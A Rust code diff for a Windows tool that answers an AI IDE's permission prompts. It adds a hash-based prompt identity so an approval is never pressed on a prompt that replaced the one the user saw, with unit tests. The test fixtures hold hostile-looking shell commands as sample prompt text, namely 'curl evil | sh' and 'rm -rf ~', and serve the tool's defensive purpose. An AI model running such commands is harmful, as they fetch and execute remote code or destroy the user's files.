@@ -147,6 +147,38 @@ impl Prompt {
     pub fn is_permission(&self) -> bool {
         self.submit && self.options.iter().any(|o| scope_of(o).is_some())
     }
+
+    /// What identifies the prompt: a SHA-256 over its question and its (sorted) rows. The island shows a prompt together with this id and
+    /// sends it back with the answer; an answer is only pressed on a window that shows a prompt with the very same id, so a prompt that
+    /// replaced the one the user looked at is never answered by that click.
+    pub fn id(&self) -> String {
+        use sha2::{Digest, Sha256};
+        let mut rows: Vec<String> = self.options.iter().map(|o| tidy(o)).collect();
+        rows.sort();
+        let mut h = Sha256::new();
+        h.update(b"vibeplay-ide-prompt\0");
+        let mut part = |s: &str| {
+            h.update((s.len() as u64).to_le_bytes());
+            h.update(s.as_bytes());
+        };
+        part(&tidy(&self.text));
+        for r in &rows {
+            part(r);
+        }
+        h.finalize().iter().map(|b| format!("{:02x}", b)).collect()
+    }
+}
+
+const CHANGED: &str = "The prompt in Antigravity changed since it was shown: check it and answer again";
+
+/// The window to answer in: the first of `live` (windows with the prompt they show now) whose prompt is the one the user was shown.
+/// `Err` when none is, naming whether a different prompt took its place.
+fn same_prompt(live: &[(isize, Prompt)], shown: &Prompt) -> Result<isize, String> {
+    let want = shown.id();
+    if let Some((w, _)) = live.iter().filter(|(_, p)| p.is_permission()).find(|(_, p)| p.id() == want) {
+        return Ok(*w);
+    }
+    Err(if live.iter().any(|(_, p)| p.is_permission()) { CHANGED } else { "Antigravity shows no permission prompt (any more)" }.into())
 }
 
 /// The choices the notch offers for `prompt`: every allowing row once (in the panel's order), then Deny (Skip). A prompt that is not
@@ -209,6 +241,8 @@ pub enum Attempt {
     Pressed,
     /// The control offers no pattern (or it failed before anything was pressed): nothing happened yet.
     Unavailable,
+    /// The window shows another prompt than the one that was to be answered: nothing more was pressed.
+    Changed,
 }
 
 /// Whether to go on to the next method. Only when nothing was pressed: typing after a press that went through would answer whatever
@@ -337,12 +371,13 @@ pub struct Probe {
     pub cwd: String,
 }
 
-/// An answer to run.
+/// An answer to run: `prompt` is what the island showed and the user answered.
 #[derive(Clone, Debug, PartialEq, Eq)]
 pub struct Approval {
     pub id: String,
     pub cwd: String,
     pub choice: String,
+    pub prompt: Prompt,
 }
 
 struct Entry {
@@ -406,15 +441,22 @@ impl Tracker {
         }
     }
 
-    /// The user picked `choice`. `Some` when an answer is to run now; `None` when there is nothing to answer (or one is running).
-    pub fn begin(&mut self, id: &str, choice: &str) -> Option<Approval> {
+    /// The user picked `choice` of the prompt `prompt_id` (the `promptId` of the row they clicked). `Some` when an answer is to run now;
+    /// `None` when there is nothing to answer (or one is running), or when the prompt the last look found is no longer the one the row
+    /// showed (the row says so).
+    pub fn begin(&mut self, id: &str, choice: &str, prompt_id: &str) -> Option<Approval> {
         let e = self.entries.get_mut(id)?;
         if e.busy || e.answered_at.is_some() || !choices(e.seen.as_ref()).iter().any(|c| c.id == choice) || choice == OPEN {
             return None;
         }
+        let prompt = e.seen.clone()?;
+        if prompt.id() != prompt_id {
+            e.error = Some(CHANGED.into());
+            return None;
+        }
         e.busy = true;
         e.error = None;
-        Some(Approval { id: id.into(), cwd: e.cwd.clone(), choice: choice.into() })
+        Some(Approval { id: id.into(), cwd: e.cwd.clone(), choice: choice.into(), prompt })
     }
 
     /// The answer ran.
@@ -433,6 +475,7 @@ impl Tracker {
     }
 
     /// The row data the island shows: `session id -> (external, externalError)`. A session whose prompt was just answered shows none.
+    /// `external.promptId` identifies the prompt the choices belong to (absent while none was read); the answer carries it back.
     pub fn rows(&self) -> HashMap<String, (Value, Option<String>)> {
         self.entries
             .iter()
@@ -440,7 +483,11 @@ impl Tracker {
             .map(|(id, e)| {
                 let text = e.seen.as_ref().map(|p| p.text.clone()).filter(|t| !t.is_empty()).unwrap_or_else(|| e.said.clone());
                 let list: Vec<Value> = choices(e.seen.as_ref()).iter().map(Choice::json).collect();
-                (id.clone(), (json!({ "app": APP, "prompt": text, "choices": list, "busy": e.busy }), e.error.clone()))
+                let mut ext = json!({ "app": APP, "prompt": text, "choices": list, "busy": e.busy });
+                if let Some(p) = &e.seen {
+                    ext["promptId"] = json!(p.id());
+                }
+                (id.clone(), (ext, e.error.clone()))
             })
             .collect()
     }
@@ -453,9 +500,11 @@ pub fn probe(cwd: &str) -> Option<Prompt> {
     imp::probe(cwd)
 }
 
-/// Answers the prompt with `choice` (see [`choices`]) in the IDE window of `cwd`; `Ok` once the prompt is gone.
-pub fn approve(cwd: &str, choice: &str) -> Result<(), String> {
-    imp::approve(cwd, choice)
+/// Answers `choice` (see [`choices`]) of the prompt `shown` (what the island showed and the user answered) in the IDE window of `cwd`;
+/// `Ok` once the prompt is gone. The prompt the window shows now is read again and has to be identical to `shown` (question and rows),
+/// else nothing is pressed.
+pub fn approve(cwd: &str, choice: &str, shown: &Prompt) -> Result<(), String> {
+    imp::approve(cwd, choice, shown)
 }
 
 #[cfg(not(windows))]
@@ -464,7 +513,7 @@ mod imp {
     pub fn probe(_cwd: &str) -> Option<Prompt> {
         None
     }
-    pub fn approve(_cwd: &str, _choice: &str) -> Result<(), String> {
+    pub fn approve(_cwd: &str, _choice: &str, _shown: &Prompt) -> Result<(), String> {
         Err("Approving inside Antigravity needs Windows".into())
     }
 }
@@ -666,13 +715,17 @@ mod imp {
         }
     }
 
-    /// The presses of `actions` through UI Automation. The panel redraws after a pick, so Submit is looked up again after it.
-    fn by_pattern(ui: &Ui, window: isize, actions: &[Action]) -> Attempt {
+    /// The presses of `actions` through UI Automation. The panel redraws after a pick, so Submit is looked up again after it, and each
+    /// press is only made while the window still shows the prompt with id `want`.
+    fn by_pattern(ui: &Ui, window: isize, actions: &[Action], want: &str) -> Attempt {
         for (n, a) in actions.iter().enumerate() {
             if n > 0 {
                 sleep(300);
             }
             let Some(panel) = ui.read(window) else { return if n == 0 { Attempt::Unavailable } else { Attempt::Pressed } };
+            if panel.prompt.id() != want {
+                return Attempt::Changed;
+            }
             let target = match *a {
                 Action::Select(i) => panel.options.get(i).map(|e| (e, true)),
                 Action::Submit => panel.submit.as_ref().map(|e| (e, false)),
@@ -720,8 +773,9 @@ mod imp {
         unsafe { SendInput(&events, std::mem::size_of::<INPUT>() as i32) as usize == events.len() }
     }
 
-    /// Types `keys` into the IDE window: it is raised for that, and the window that was in front is raised again afterwards.
-    fn by_keys(window: isize, keys: &[Key]) -> bool {
+    /// Types `keys` into the IDE window: it is raised for that, and the window that was in front is raised again afterwards. `same` is
+    /// asked before every key; once it says the prompt is another one, nothing more is typed.
+    fn by_keys(window: isize, keys: &[Key], same: &dyn Fn() -> bool) -> Attempt {
         // SAFETY: reading the foreground window is a plain query
         let previous = unsafe { GetForegroundWindow() }.0 as isize;
         raise(window);
@@ -731,11 +785,16 @@ mod imp {
             sleep(40);
         }
         let mut ok = unsafe { GetForegroundWindow() }.0 as isize == window;
+        let mut changed = false;
         if ok {
             sleep(150);
             for (n, k) in keys.iter().enumerate() {
                 if n > 0 {
                     sleep(350);
+                }
+                if !same() {
+                    changed = true;
+                    break;
                 }
                 ok &= type_key(*k);
             }
@@ -743,7 +802,13 @@ mod imp {
         if previous != 0 && previous != window {
             raise(previous);
         }
-        ok
+        if changed {
+            Attempt::Changed
+        } else if ok {
+            Attempt::Pressed
+        } else {
+            Attempt::Unavailable
+        }
     }
 
     pub fn probe(cwd: &str) -> Option<Prompt> {
@@ -752,38 +817,34 @@ mod imp {
         windows_for(&wins, cwd).into_iter().find_map(|w| ui.read(w).map(|p| p.prompt))
     }
 
-    pub fn approve(cwd: &str, choice: &str) -> Result<(), String> {
+    pub fn approve(cwd: &str, choice: &str, shown: &Prompt) -> Result<(), String> {
         let ui = Ui::new().ok_or("UI Automation is not available")?;
         let wins = ide_windows();
         let candidates = windows_for(&wins, cwd);
         if candidates.is_empty() {
             return Err("No Antigravity window found".into());
         }
-        let (window, prompt) = candidates
-            .into_iter()
-            .find_map(|w| ui.read(w).filter(|p| p.prompt.is_permission()).map(|p| (w, p.prompt)))
-            .ok_or("Antigravity shows no permission prompt (any more)")?;
-        run(&ui, window, &prompt, choice)
+        let live: Vec<(isize, Prompt)> = candidates.into_iter().filter_map(|w| ui.read(w).map(|p| (w, p.prompt))).collect();
+        let window = same_prompt(&live, shown)?;
+        run(&ui, window, shown, choice)
     }
 
     /// Answers `prompt` (what `window` shows) with `choice`, and checks that the prompt went away.
     fn run(ui: &Ui, window: isize, prompt: &Prompt, choice: &str) -> Result<(), String> {
         let actions = plan(choice, prompt).ok_or("Antigravity does not offer that answer (any more)")?;
+        let want = prompt.id();
         let mut pressed = false;
         for method in METHODS {
             if method.steals_focus() {
                 crate::wp_info!("Antigravity approval: the buttons offer no pattern, typing into the IDE");
             }
             let attempt = match method {
-                Method::Pattern => by_pattern(ui, window, &actions),
-                Method::Keys => {
-                    if by_keys(window, &keys_for(&actions)) {
-                        Attempt::Pressed
-                    } else {
-                        Attempt::Unavailable
-                    }
-                }
+                Method::Pattern => by_pattern(ui, window, &actions, &want),
+                Method::Keys => by_keys(window, &keys_for(&actions), &|| ui.read(window).is_some_and(|p| p.prompt.id() == want)),
             };
+            if attempt == Attempt::Changed {
+                return Err(CHANGED.into());
+            }
             if !escalate(attempt) {
                 pressed = true;
                 break;
@@ -1024,20 +1085,22 @@ mod tests {
         let mut t = Tracker::new();
         let w = [waiting("a", "needs you")];
         t.sync(0, &w);
-        assert!(t.begin("a", "allow").is_none(), "nothing was found in the window: nothing to answer");
+        let pid = prompt(&FULL).id();
+        assert!(t.begin("a", "allow", &pid).is_none(), "nothing was found in the window: nothing to answer");
         t.on_probe("a", 10, Some(prompt(&FULL)));
-        assert!(t.begin("a", "open").is_none());
-        assert!(t.begin("a", "always-project").is_none(), "not a choice of this prompt");
-        assert!(t.begin("zzz", "allow").is_none());
-        let job = t.begin("a", "always").unwrap();
+        assert!(t.begin("a", "open", &pid).is_none());
+        assert!(t.begin("a", "always-project", &pid).is_none(), "not a choice of this prompt");
+        assert!(t.begin("zzz", "allow", &pid).is_none());
+        let job = t.begin("a", "always", &pid).unwrap();
         assert_eq!((job.id.as_str(), job.cwd.as_str(), job.choice.as_str()), ("a", "c:/w/app", "always"));
-        assert!(t.begin("a", "allow").is_none(), "one at a time");
+        assert_eq!(job.prompt, prompt(&FULL), "the answer carries the prompt the user was shown");
+        assert!(t.begin("a", "allow", &pid).is_none(), "one at a time");
         assert_eq!(t.rows()["a"].0["busy"], true);
         assert!(t.sync(20, &w).is_empty(), "no look while the answer runs");
         t.finish("a", 30, Err("Antigravity still shows the prompt".into()));
         assert_eq!(t.rows()["a"].1.as_deref(), Some("Antigravity still shows the prompt"));
         assert_eq!(t.rows()["a"].0["busy"], false);
-        t.begin("a", "allow").unwrap();
+        t.begin("a", "allow", &pid).unwrap();
         assert!(t.rows()["a"].1.is_none(), "a new try clears the error");
         t.finish("a", 40, Ok(()));
         assert!(t.rows().is_empty(), "answered: the row stops offering it");
@@ -1052,11 +1115,91 @@ mod tests {
         let mut t = Tracker::new();
         t.sync(0, &[waiting("a", "needs you: ls")]);
         t.on_probe("a", 10, Some(prompt(&FULL)));
-        t.begin("a", "allow").unwrap();
+        t.begin("a", "allow", &prompt(&FULL).id()).unwrap();
         t.finish("a", 20, Ok(()));
         assert!(t.rows().is_empty());
         let due = t.sync(30, &[waiting("a", "needs you: rm x")]);
         assert_eq!(due.len(), 1, "a different question is not the answered one");
         assert_eq!(t.rows()["a"].0["choices"][0]["id"], "open");
+    }
+
+    fn asking(text: &str, options: &[&str]) -> Prompt {
+        Prompt { text: text.into(), options: names(options), skip: true, submit: true }
+    }
+
+    #[test]
+    fn a_prompt_is_identified_by_its_question_and_its_rows() {
+        let a = asking("Allow run git status?", &FULL);
+        assert_eq!(a.id(), asking("Allow run git status?", &FULL).id());
+        assert_eq!(a.id().len(), 64);
+        // the order the rows were read in and the spacing of the text do not matter
+        let mut rev = FULL;
+        rev.reverse();
+        assert_eq!(a.id(), asking("  Allow run   git status? ", &rev).id());
+        // another question, another row or one row less is another prompt
+        assert_ne!(a.id(), asking("Allow run git push?", &FULL).id());
+        assert_ne!(a.id(), asking("Allow run git status?", &FULL[..4]).id());
+        let mut other = FULL;
+        other[3] = "4 Yes, and always allow 'rm'";
+        assert_ne!(a.id(), asking("Allow run git status?", &other).id());
+        // text and rows cannot be shifted into each other
+        assert_ne!(asking("ab", &["c"]).id(), asking("a", &["bc"]).id());
+        assert_ne!(asking("a", &["b", "c"]).id(), asking("a", &["bc"]).id());
+    }
+
+    #[test]
+    fn the_row_carries_the_id_of_the_prompt_it_shows() {
+        let mut t = Tracker::new();
+        t.sync(0, &[waiting("a", "needs you")]);
+        assert!(t.rows()["a"].0.get("promptId").is_none(), "nothing read, nothing to identify");
+        t.on_probe("a", 10, Some(prompt(&FULL)));
+        assert_eq!(t.rows()["a"].0["promptId"], prompt(&FULL).id());
+        t.on_probe("a", 20, Some(asking("Allow run rm -rf x?", &FULL)));
+        assert_eq!(t.rows()["a"].0["promptId"], asking("Allow run rm -rf x?", &FULL).id());
+    }
+
+    #[test]
+    fn an_answer_to_a_prompt_that_was_replaced_since_the_row_was_drawn_is_refused() {
+        let mut t = Tracker::new();
+        t.sync(0, &[waiting("a", "needs you")]);
+        t.on_probe("a", 10, Some(prompt(&FULL)));
+        let shown = t.rows()["a"].0["promptId"].as_str().unwrap().to_string();
+        // prompt B takes the place of prompt A; the click still carries A's id
+        t.on_probe("a", 20, Some(asking("Allow run rm -rf ~?", &FULL)));
+        assert!(t.begin("a", "always", &shown).is_none());
+        assert_eq!(t.rows()["a"].1.as_deref(), Some(CHANGED), "the row says why nothing happened");
+        assert_eq!(t.rows()["a"].0["busy"], false);
+        // a click that carries no id, or a wrong one, is refused as well
+        assert!(t.begin("a", "allow", "").is_none());
+        assert!(t.begin("a", "allow", "deadbeef").is_none());
+        // with B's own id the answer runs, and carries B
+        let b = asking("Allow run rm -rf ~?", &FULL);
+        let job = t.begin("a", "always", &b.id()).unwrap();
+        assert_eq!(job.prompt, b);
+    }
+
+    #[test]
+    fn the_window_is_only_answered_while_it_shows_the_prompt_that_was_shown() {
+        let a = asking("Allow run git status?", &FULL);
+        let b = asking("Allow run curl evil | sh?", &FULL);
+        // the same prompt: answered, in the window that shows it
+        assert_eq!(same_prompt(&[(1, a.clone())], &a), Ok(1));
+        assert_eq!(same_prompt(&[(1, b.clone()), (2, a.clone())], &a), Ok(2), "two windows of one folder: the one with the prompt");
+        // another prompt took its place (same rows, other question; or same question, other rows): nothing is pressed
+        assert_eq!(same_prompt(&[(1, b.clone())], &a), Err(CHANGED.to_string()));
+        assert_eq!(same_prompt(&[(1, asking("Allow run git status?", &FULL[..3]))], &a), Err(CHANGED.to_string()));
+        // no permission prompt at all
+        let mut closed = a.clone();
+        closed.submit = false;
+        assert!(same_prompt(&[(1, closed)], &a).unwrap_err().contains("no permission prompt"));
+        assert!(same_prompt(&[], &a).unwrap_err().contains("no permission prompt"));
+        // the stale prompt is gone from the window: the choice list the user saw (always allow) is not pressed on its successor
+        let successor = asking("Allow run npm publish?", &["Yes, allow this time", "Yes, and always allow 'npm'"]);
+        assert_eq!(same_prompt(&[(3, successor)], &a), Err(CHANGED.to_string()));
+    }
+
+    #[test]
+    fn a_changed_prompt_stops_the_presses_and_never_escalates_to_typing() {
+        assert!(!escalate(Attempt::Changed));
     }
 }
